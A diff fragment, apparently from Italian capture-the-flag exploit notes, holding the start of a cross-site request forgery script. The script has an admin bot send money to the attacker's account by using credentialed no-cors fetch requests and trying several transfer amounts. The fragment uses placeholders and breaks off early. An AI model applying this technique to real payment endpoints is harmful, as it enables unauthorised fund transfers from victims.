@@ -3747,7 +3747,7 @@ for t in ts: t.join()
   Saldo dell'admin ignoto -> provo piu' importi, il primo <= saldo passa.
   fetch no-cors+credentials manda il cookie del bot cross-site senza preflight. -->
 <script>
-const URL_ = "<<<http://CHALLENGE/sendmoney>>>";   // endpoint sensibile
+const URL_ = "<<<http://CHALLENGE/ENDPOINT>>>";   // endpoint sensibile (es. bonifico)
 const ME   = "<<<IL_TUO_UTENTE>>>";                 // destinatario = tu
 const FIELDS = (a) => "to=" + encodeURIComponent(ME) + "&amount=" + a + "&description=cv";
 (async () => {
